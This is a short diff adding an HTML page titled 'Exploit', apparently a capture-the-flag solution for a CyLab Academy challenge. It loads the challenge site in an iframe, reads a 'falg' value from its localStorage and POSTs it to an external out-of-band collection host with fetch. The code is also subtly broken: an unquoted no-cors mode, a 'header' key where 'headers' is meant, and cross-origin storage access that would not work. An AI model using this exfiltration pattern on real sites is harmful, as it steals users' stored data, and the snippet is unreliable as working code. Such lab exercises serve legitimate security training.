@@ -1,0 +1,30 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="utf-8">
+    <title>Exploit</title>
+</head>
+<body>
+
+   <iframe src="http://chatelaine.cylabacademy.net:21853/"></iframe>
+
+    <script>
+      const iframe = document.querySelector("iframe");
+
+      iframe.onload = () => {
+        var flag = iframe.localStorage.getItem("falg");
+      
+       fetch("http://puzkokgcicbwmdcuftmlspyp6nf43zkel.oast.fun",
+         {
+        mode:no-cors,
+        method:"POST",
+        header: {"content-Type":"text/plain"},
+        body: JSON.stringify({key:flag})
+         });
+      
+
+};
+    </script>
+
+</body>
+</html>
